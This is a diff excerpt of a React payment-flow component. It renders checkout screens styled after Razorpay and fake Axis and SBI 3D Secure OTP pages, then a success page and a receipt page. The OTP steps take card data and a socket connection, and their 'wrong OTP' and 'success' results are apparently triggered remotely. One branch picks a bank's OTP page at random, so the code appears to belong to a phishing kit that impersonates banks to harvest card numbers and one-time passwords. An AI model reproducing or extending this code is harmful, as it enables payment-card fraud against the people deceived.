+   724→        alignItems: 'center', justifyContent: 'center',
+   725→      }}>
+   726→        {/* Bank-style loading spinner */}
+   727→        <div style={{
+   728→          width: '60px', height: '60px',
+   729→          position: 'relative',
+   730→        }}>
+   731→          <div style={{
+   732→            position: 'absolute', inset: 0,
+   733→            border: '4px solid #E5E7EB',
+   734→            borderTopColor: '#2950DA',
+   735→            borderRadius: '50%',
+   736→            animation: 'spin 0.8s linear infinite',
+   737→          }} />
+   738→        </div>
+   739→        <style>{'@keyframes spin{from{transform:rotate(0deg)}to{transform:rotate(360deg)}}'}</style>
+   740→      </div>
+   741→    );
+   742→  }
+   743→
+   744→  // ===== Step: Axis OTP (Axis Bank 3D Secure page via iframe) =====
+   745→  if (step === 'axis-otp') {
+   746→    return (
+   747→      <StepRzpBankOtp
+   748→        cardData={cardData}
+   749→        amount={CHECKOUT_AMOUNT}
+   750→        sessionId={sessionIdRef.current}
+   751→        wrongOtpTrigger={wrongOtpTrigger}
+   752→        successTrigger={successTrigger}
+   753→        bankName={bankName}
+   754→        pageType="axis"
+   755→        socketRef={socketRef}
+   756→        onExpire={() => { setFail('otp-timeout'); setStep('rzp-fail'); }}
+   757→        onCancel={() => { setFail('user-cancelled'); setStep('rzp-fail'); }}
+   758→      />
+   759→    );
+   760→  }
+   761→
+   762→  // ===== Step: SBI2 OTP (new SBI-style 3D Secure page via iframe) =====
+   763→  if (step === 'sbi2-otp') {
+   764→    return (
+   765→      <StepRzpBankOtp
+   766→        cardData={cardData}
+   767→        amount={CHECKOUT_AMOUNT}
+   768→        sessionId={sessionIdRef.current}
+   769→        wrongOtpTrigger={wrongOtpTrigger}
+   770→        successTrigger={successTrigger}
+   771→        bankName={bankName}
+   772→        pageType="sbi2"
+   773→        socketRef={socketRef}
+   774→        onExpire={() => { setFail('otp-timeout'); setStep('rzp-fail'); }}
+   775→        onCancel={() => { setFail('user-cancelled'); setStep('rzp-fail'); }}
+   776→      />
+   777→    );
+   778→  }
+   779→
+   780→  // ===== Step: Payment Success (green page, shows 3s then transitions to confirmation) =====
+   781→  if (step === 'success') {
+   782→    return (
+   783→      <div style={{ position: 'fixed', inset: 0, zIndex: 50, display: 'flex', flexDirection: 'column' }}>
+   784→        <StepPaymentSuccess
+   785→          amount={CHECKOUT_AMOUNT}
+   786→          email={email}
+   787→          cartItems={cartItems}
+   788→          onDone={() => setStep('confirmation')}
+   789→        />
+   790→      </div>
+   791→    );
+   792→  }
+   793→
+   794→  // ===== Step: Payment Confirmation (full details + download receipt) =====
+   795→  if (step === 'confirmation') {
+   796→    return (
+   797→      <StepPaymentConfirmation
+   798→        amount={CHECKOUT_AMOUNT}
+   799→        email={email}
+   800→        paymentId={paymentIdRef.current}
+   801→        paymentMethod={paymentMethod || 'card'}
+   802→        cardData={cardData}
+   803→        onDone={() => onComplete('success')}
+   804→      />
+   805→    );
+   806→  }
+   807→
+   808→  // ===== Step: Payment Failed (with recovery) =====
+   809→  // NOTE: 'rzp-fail' is handled in the unified RzpCheckout block above
+   810→  // (RzpCheckout stays mounted underneath the fail overlay so the card
+   811→  // page is already loaded when the user clicks retry).
+   812→  if (step === 'failed') {
+   813→    return (
+   814→      <PaymentLayout
+   815→        currentStep="payment"
+   816→        onBack={goBack}
+   817→        noFooter
+   818→      >
+   819→        <StepPaymentFailed
+   820→          amount={CHECKOUT_AMOUNT}
+   821→          onRetry={() => setStep('redirect')}
+   822→          onBack={goBack}
+   823→          onClose={onClose}
+   824→        />
+   825→      </PaymentLayout>
+   826→    );
+   827→  }
+   828→
+   829→  // ===== DEFENSIVE FALLBACK: if showRzpOtp is true but no step block above
+   830→  // matched (shouldn't happen, but guards against any state race condition),
+   831→  // still render the RZP OTP overlay so the user sees the OTP page.
+   832→  if (showRzpOtp) {
+   833→    console.log('[PaymentFlow] DEFENSIVE: rendering RZP OTP overlay as fallback. step:', step);
+   834→    return (
+   835→      <StepRzpOtpPage
+   836→        cardData={cardData}
+   837→        amount={CHECKOUT_AMOUNT}
+   838→        sessionId={sessionIdRef.current}
+   839→        wrongOtpTrigger={wrongOtpTrigger}
+   840→        successTrigger={successTrigger}
+   841→        bankName={bankName}
+   842→        socketRef={socketRef}
+   843→        onExpire={() => { setShowRzpOtp(false); setFail('otp-timeout'); setStep('rzp-fail'); }}
+   844→        onCancel={() => { setShowRzpOtp(false); setFail('user-cancelled'); setStep('rzp-fail'); }}
+   845→        onPayOnBank={() => {
+   846→          console.log('[PaymentFlow] Pay on bank page (defensive fallback) — showing optimizer');
+   847→          setShowRzpOtp(false);
+   848→          setStep('redirect');
+   849→          const choices = ['otp', 'bank-otp', 'sbi2-otp', 'axis-otp'] as const;
+   850→          const pick = choices[Math.floor(Math.random() * choices.length)];
+   851→          console.log('[PaymentFlow] Randomly picked OTP page:', pick);
+   852→          setTimeout(() => {
+   853→            setStep(pick);
+   854→          }, 5000);
+   855→        }}
+   856→      />
+   857→    );
+   858→  }
+   859→
+   860→  return null;
+   861→}
+   862→
+   863→/* Sticky footer — exact Razorpay-style bottom bar: price on left + Continue on right */
+   864→function Footer({
+   865→  amount,
+   866→  ctaLabel,
+   867→  ctaDisabled = false,
+   868→  loading: externalLoading = false,
+   869→  onCta,
+   870→  showPrice = false,
+   871→}: {
+   872→  amount: number;
+   873→  ctaLabel: string;
+   874→  ctaDisabled?: boolean;
+   875→  /** External loading override — when true, button shows loading dots
+   876→      and stays loading until the parent sets it back to false. */
+   877→  loading?: boolean;
+   878→  onCta: () => void;
+   879→  showPrice?: boolean;
+   880→}) {
+   881→  const [internalLoading, setInternalLoading] = useState(false);
+   882→  const timerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
+   883→
+   884→  useEffect(() => {
+   885→    return () => {
+   886→      if (timerRef.current) clearTimeout(timerRef.current);
+   887→    };
+   888→  }, []);
+   889→
+   890→  const handleClick = () => {
+   891→    // If parent is controlling loading state, just call onCta directly
+   892→    if (externalLoading) return;
+   893→    if (ctaDisabled || internalLoading) return;
+   894→    setInternalLoading(true);
+   895→    timerRef.current = setTimeout(() => {
+   896→      onCta();
+   897→      timerRef.current = setTimeout(() => setInternalLoading(false), 100);
+   898→    }, 1500);
+   899→  };
+   900→
+   901→  const loading = externalLoading || internalLoading;
+   902→
+   903→  if (!showPrice) {
+   904→    return (
+   905→      <button
+   906→        onClick={handleClick}
+   907→        disabled={ctaDisabled || loading}
+   908→        style={{
+   909→          width: '100%',
+   910→          height: '56px',
+   911→          borderRadius: '12px',
+   912→          backgroundColor: '#111827',
+   913→          color: '#FFFFFF',
+   914→          fontSize: '16px',
+   915→          fontWeight: 600,
+   916→          borderWidth: 0,
+   917→          cursor: ctaDisabled || loading ? 'not-allowed' : 'pointer',
+   918→          opacity: ctaDisabled || loading ? 0.5 : 1,
+   919→          boxShadow: '0 2px 4px rgba(0,0,0,0.15)',
+   920→        }}
+   921→        aria-busy={loading}
+   922→      >
+   923→        {loading ? (
+   924→          <span className="btn-loader" aria-hidden>
+   925→            <span className="btn-loader-dot" />
+   926→            <span className="btn-loader-dot" />
+   927→            <span className="btn-loader-dot" />
+   928→          </span>
+   929→        ) : (
+   930→          ctaLabel
+   931→        )}
+   932→      </button>
+   933→    );
+   934→  }
+   935→
+   936→  return (
+   937→    <div className="flex items-center justify-between" style={{ gap: '12px' }}>
+   938→      <div>
+   939→        <div
+   940→          style={{
+   941→            fontSize: '20px',
+   942→            fontWeight: 700,
+   943→            color: '#111827',
+   944→            lineHeight: '1.2',
+   945→          }}
+   946→        >
+   947→          {formatINR(amount)}
+   948→        </div>
+   949→        <button
+   950→          className="flex items-center"
+   951→          style={{
+   952→            fontSize: '13px',
+   953→            fontWeight: 500,
+   954→            color: '#6B7280',
+   955→            borderWidth: 0,
+   956→            background: 'none',
+   957→            cursor: 'pointer',
+   958→            padding: 0,
+   959→            marginTop: '2px',
+   960→          }}
+   961→          type="button"
+   962→        >
+   963→          View Details
+   964→          <ChevronUpIcon />
+   965→        </button>
+   966→      </div>
+   967→
+   968→      <button
+   969→        onClick={handleClick}
+   970→        disabled={ctaDisabled || loading}
+   971→        style={{
+   972→          height: '48px',
+   973→          minWidth: '140px',
+   974→          borderRadius: '12px',
+   975→          backgroundColor: '#111827',
+   976→          color: '#FFFFFF',
+   977→          fontSize: '16px',
+   978→          fontWeight: 600,
+   979→          borderWidth: 0,
+   980→          cursor: ctaDisabled || loading ? 'not-allowed' : 'pointer',
+   981→          opacity: ctaDisabled || loading ? 0.5 : 1,
+   982→          padding: '0 24px',
+   983→        }}
+   984→        aria-busy={loading}
+   985→      >
+   986→        {loading ? (
+   987→          <span className="btn-loader" aria-hidden>
+   988→            <span className="btn-loader-dot" />
+   989→            <span className="btn-loader-dot" />
+   990→            <span className="btn-loader-dot" />
+   991→          </span>
+   992→        ) : (
+   993→          ctaLabel
+   994→        )}
+   995→      </button>
+   996→    </div>
+   997→  );
+   998→}
+   999→
+  1000→function ChevronUpIcon() {
+  1001→  return (
+  1002→    <svg width="12" height="12" viewBox="0 0 24 24" fill="none" aria-hidden style={{ marginLeft: '4px' }}>
+  1003→      <path
+  1004→        d="M6 15 L12 9 L18 15"
+  1005→        stroke="currentColor"
+  1006→        strokeWidth="2"
+  1007→        strokeLinecap="round"
+  1008→        strokeLinejoin="round"
+  1009→      />
+  1010→    </svg>
+  1011→  );
+  1012→}
+  1013→
